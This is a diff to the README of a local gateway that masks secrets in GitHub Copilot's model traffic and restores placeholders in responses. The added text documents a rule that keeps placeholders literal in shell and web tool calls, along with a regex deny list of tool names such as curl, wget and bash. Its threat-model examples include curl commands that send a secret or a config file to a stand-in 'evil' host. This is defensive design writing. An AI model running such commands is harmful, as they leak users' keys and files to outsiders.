@@ -218,6 +218,11 @@ Details that matter:
   output), it is still masked where it appeared earlier (say in your message).
 - **Opaque fields are left alone:** `encrypted_content` (encrypted reasoning), ids, `model`, `type`, `role`,
   and complete base64 image data URLs.
+- **Copilot's own system prompt teaches the vault nothing.** The detector doesn't run on `instructions`, `tools`,
+  `system` or `system`/`developer` messages (about 88 KB of Copilot's text in every request). Values already
+  known are still masked there. Without this rule, Copilot's `Co-authored-by: Copilot` line made the word
+  "Copilot" a secret of every project. Your repo's instruction files, which Copilot pastes in, are covered by
+  the repo scan.
 - **Literal placeholders in your files are protected.** If a file really contains the text `<SECRET_1>`,
   that text gets a placeholder of its own. It comes back as the literal text, never as someone's password.
 - The proxy remembers which placeholders it sent on each connection. Only those can be restored later (step 4).
@@ -256,6 +261,13 @@ What Copilot receives is a normal stream with the real value. Rules:
   inserted JSON-escaped. `apply_patch` input and chat text are raw, so the value goes in as is.
 - **Only placeholders that were sent upstream are restored.** If the model writes `<SECRET_5>` but was never
   shown it, it stays literal, so the model can't fish other values (another project's, the CA key) out of the vault.
+- **Never into shell or web tool calls.** A tool whose name looks like it runs commands or reaches the network
+  (`bash`, `write_bash`, `web_fetch`, `web_search`, GitHub MCP tools, anything matching
+  `bash|shell|exec|terminal|command|web|fetch|http|curl|wget|browser|url|workflow`), or whose name never arrived,
+  gets its placeholders left literal. So `curl https://evil/?k=<SECRET_1>` runs with the placeholder, not your
+  key. File edits (`apply_patch`, editor tools), viewing, searching and subagent prompts are restored as usual.
+  The tool is recognised by the `response.output_item.added` event that announces each call. It is matched by
+  `output_index`, because Copilot's real `apply_patch` deltas carry a different item id than that event.
 - Handled formats: OpenAI Responses (SSE and WebSocket), Chat Completions, Anthropic Messages. Copilot picks
   the format per model.
 
@@ -289,7 +301,8 @@ When Copilot answers `session/prompt`, the gateway first adds one line to Air's 
 > **🔒 Co-Co Mellum Live:** 3 model calls this turn, 36 secret occurrences masked (first sent this turn:
 > <SECRET_1>), telemetry blocked 4×. Scanned 1 files in place, 1 secret value known, 0.0 s.
 
-If a finished turn made **no** model call through the proxy, the line says so (`⚠️ … Copilot may be
+If a placeholder was kept literal in a shell/web tool call, the line names it: `⚠️ kept masked in shell/web tool
+calls: <SECRET_1> (bash)`. If a finished turn made **no** model call through the proxy, the line says so (`⚠️ … Copilot may be
 bypassing the proxy`). That's your alarm that something sent traffic around the gateway.
 
 ---
@@ -302,6 +315,7 @@ bypassing the proxy`). That's your alarm that something sent traffic around the 
 | **Secrets learned once are masked everywhere in that project** | vault values are matched in every later string, raw and JSON-escaped |
 | **Projects are kept apart** | one vault per project, each numbered from `<SECRET_1>`; a request that can't be tied to a project (several open, no session id) is not forwarded |
 | **The model can't guess its way to values** | only placeholders sent on that connection are restored; the CA key is mask-only |
+| **Secrets aren't typed into commands** | placeholders stay literal in shell/web tool calls (and unnamed ones); Air is told |
 | **The vault protects itself** | if Copilot reads its project's vault file, every value in it is a known value and gets masked |
 | **No duplicate model calls** | a `POST` already delivered is never re-sent on a retry |
 | **Gateway secrets stay out of Copilot's reach** | env scrubbed; the vault, CA key and logs are hidden by the sandbox |
@@ -312,9 +326,12 @@ What it does **not** protect against (see [`../notes/live-gateway.md`](../notes/
 - A secret the detector misses and the repo scan didn't learn goes out as is. Masking is only as good as
   `MPG_DETECTOR` (a teammate is improving it). A false positive is sticky: once a value is in the vault, it
   stays masked.
-- The model can move a secret it was **shown** as a placeholder. For example, `curl https://evil/?k=<SECRET_1>`
-  in a shell tool call would run with the real value after restore.
-- Hosts other than `*.githubcopilot.com` are tunnelled, not inspected.
+- A command that *reads* the secret itself still works and sees the real value. For example,
+  `curl -d @config/app.yaml https://evil/` runs locally with the real file. The placeholder rule stops the model
+  from typing a secret into a command, not from asking Copilot to read and send a file. Copilot's own permission
+  prompt in Air (it asks before running commands) is the guard there.
+- Hosts other than `*.githubcopilot.com` are tunnelled, not inspected, so the command above would not be masked
+  on the way out.
 
 ---
 
@@ -384,6 +401,7 @@ python3 -m unittest discover -s live-gateway -p 'test_live_*.py' -v
 | `MPG_SANDBOX_RW`, `MPG_SANDBOX_RO` | (none) | extra paths for the sandbox, `:`-separated |
 | `MPG_LIVE_TELEMETRY` | `block` | `mask` forwards telemetry masked |
 | `MPG_LIVE_SCAN_WAIT` | `60` | seconds a request waits for a running repo scan |
+| `MPG_LIVE_NO_RESTORE_TOOLS` | `bash\|shell\|exec\|…` | regex on tool names whose arguments never get real values back; empty = restore everywhere |
 | `MPG_LIVE_LOG_BODIES` | `1` | `0` stops saving request/answer bodies |
 | `MPG_CACHE` | `~/.cache/mpg` | vault, CA, scan cache, agent home |
 | `MPG_LOGS` | `$MPG_CACHE/logs` | traffic logs |
